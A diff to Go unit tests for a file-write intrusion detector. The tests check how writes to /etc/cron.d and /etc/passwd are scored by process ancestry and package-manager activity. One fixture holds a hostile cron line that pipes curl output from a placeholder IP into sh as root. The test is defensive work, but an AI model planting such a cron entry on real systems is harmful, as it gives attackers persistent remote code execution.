@@ -29,7 +29,7 @@ func testSensitiveWriteCronDangerVeto(t *testing.T, ancestry bool) {
 	if ancestry {
 		pkgManagerLogs = nil
 		oldProbe := AncestryProvenance
-		AncestryProvenance = func(uint32) string { return "ancestor is control panel maintenance" }
+		AncestryProvenance = func(uint32) (string, bool) { return "ancestor is control panel maintenance", false }
 		t.Cleanup(func() { AncestryProvenance = oldProbe })
 	}
 
@@ -58,12 +58,12 @@ func TestSensitiveFileRewriteKeepsTheWritersDemotion(t *testing.T) {
 	const path = "/etc/cron.d/test"
 	benign, hostile := []byte("0 1 * * * root /usr/bin/true\n"), []byte("* * * * * root curl -s http://192.0.2.1/x | sh\n")
 
-	AncestryProvenance = func(uint32) string { return "ancestor is package manager" }
+	AncestryProvenance = func(uint32) (string, bool) { return "ancestor is package manager", false }
 	first, ok := EvaluateSensitiveFileRewrite(SensitiveWrite{}, path, 0, 4242, "sh", nil, true)
 	if !ok || first.Severity != alert.Warning {
 		t.Fatalf("first write = %+v %v, want a demoted warning", first, ok)
 	}
-	AncestryProvenance = func(uint32) string { return "" }
+	AncestryProvenance = func(uint32) (string, bool) { return "", true }
 	later, ok := EvaluateSensitiveFileRewrite(first, path, 0, 4242, "sh", benign, true)
 	if !ok || later.Severity != alert.Warning || later.Details != first.Details {
 		t.Fatalf("later write of an exited writer = %+v %v", later, ok)
@@ -85,7 +85,7 @@ func TestSensitiveFileRewriteKeepsTheWritersDemotion(t *testing.T) {
 func TestSensitiveFileRewriteRequiresCurrentEvidence(t *testing.T) {
 	disableSensitiveProvenanceForTest(t)
 	const path = "/etc/cron.d/test"
-	AncestryProvenance = func(uint32) string { return "ancestor is control panel maintenance" }
+	AncestryProvenance = func(uint32) (string, bool) { return "ancestor is control panel maintenance", false }
 	first, ok := EvaluateSensitiveFileRewrite(SensitiveWrite{}, path, 0, 4242, "writer", nil, true)
 	if !ok || first.Severity != alert.Warning {
 		t.Fatal("expected ancestry demotion")
@@ -106,6 +106,41 @@ func TestSensitiveFileRewriteRequiresCurrentEvidence(t *testing.T) {
 		if !ok || f.Severity != tc.want || strings.Contains(f.Details, "demoted") {
 			t.Errorf("%+v: finding = %+v, emit = %t", tc, f, ok)
 		}
+	}
+}
+
+func TestSensitiveFileRewriteRechecksAncestryDuringPackageActivity(t *testing.T) {
+	disableSensitiveProvenanceForTest(t)
+	const panel = "ancestor is control panel maintenance"
+	logPath := filepath.Join(t.TempDir(), "transaction.log")
+	if err := os.WriteFile(logPath, nil, 0o600); err != nil {
+		t.Fatal(err)
+	}
+	write := func(prior SensitiveWrite, reason string, vanished bool) SensitiveWrite {
+		t.Helper()
+		AncestryProvenance = func(uint32) (string, bool) { return reason, vanished }
+		w, ok := EvaluateSensitiveFileRewrite(prior, "/etc/passwd", 0, 4242, "writer", nil, true)
+		if !ok {
+			t.Fatal("missing write finding")
+		}
+		return w
+	}
+	first := write(SensitiveWrite{}, panel, false)
+	if first.Severity != alert.Warning || !strings.Contains(first.Details, panel) {
+		t.Fatalf("first write = %+v, want panel warning", first)
+	}
+	pkgManagerLogs = []string{logPath}
+	intact := write(first, panel, false)
+	broken := write(intact, "", false)
+	if intact.Severity != alert.Warning || broken.Severity != alert.Warning {
+		t.Fatal("package activity should still lower both writes")
+	}
+	pkgManagerLogs = nil
+	if got := write(intact, "", true); got.Severity != alert.Warning || !strings.Contains(got.Details, panel) {
+		t.Errorf("lost verified ancestry after exit: %+v", got)
+	}
+	if got := write(broken, "", true); got.Severity != alert.High {
+		t.Errorf("broken ancestry counted again after exit: %+v", got)
 	}
 }
 
